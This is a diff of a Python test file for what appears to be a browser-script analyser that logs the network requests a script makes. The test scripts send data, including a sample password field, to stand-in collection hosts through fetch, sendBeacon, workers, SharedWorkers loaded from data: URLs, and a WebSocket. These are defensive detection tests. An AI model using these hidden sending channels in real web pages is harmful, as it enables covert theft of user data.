@@ -20,6 +20,11 @@ def _send(body: str, more: str = "") -> str:
     return f"fetch('{_TO}', {{method: 'POST', {body and 'body: ' + body + ','} {more}}}).catch(() => 0);"
 
 
+def _shared(code: str) -> str:
+    """D'un fichier, Chromium n'en lance un que depuis une adresse `data:`."""
+    return f"new SharedWorker('data:text/javascript,' + encodeURIComponent(`{code}`))"
+
+
 def _posts(result) -> list[tuple[str, str | None, bool]]:
     return [(n.url, n.post_data, n.truncated("post_data")) for n in result.network if n.method == "POST"]
 
@@ -31,8 +36,8 @@ def _posts(result) -> list[tuple[str, str | None, bool]]:
     (f"navigator.sendBeacon('{_TO}')", None),
     (_send("new Blob([])"), None),
     (f"new Worker(URL.createObjectURL(new Blob([`{_send('new Blob([1, 2])')}`])))", "12"),
-    (f"new SharedWorker(URL.createObjectURL(new Blob([`{_send('new Blob([1, 2])')}`])))", "12"),
-    (f"new SharedWorker(URL.createObjectURL(new Blob([`{_send(repr('mdp=abc'))} close()`])))", "mdp=abc"),
+    (_shared(_send("new Blob([1, 2])")), "12"),
+    (_shared(_send("'mdp=abc'") + "close()"), "mdp=abc"),
 ], ids=["texte", "fichier", "signal", "signal vide", "fichier vide", "worker", "SharedWorker", "SharedWorker qui se ferme"])
 def test_what_a_script_sends_is_read(script, body):
     result = _judge(script)
@@ -52,7 +57,7 @@ document.forms[0].submit()"""))
 
 
 def test_the_websocket_of_a_shared_worker_is_listed():
-    result = _judge("new SharedWorker(URL.createObjectURL(new Blob([`new WebSocket('wss://collecte.example/ws')`])))")
+    result = _judge(_shared("new WebSocket('wss://collecte.example/ws')"))
     assert ("wss://collecte.example/ws", "websocket") in {(n.url, n.resource_type) for n in result.network}
 
 
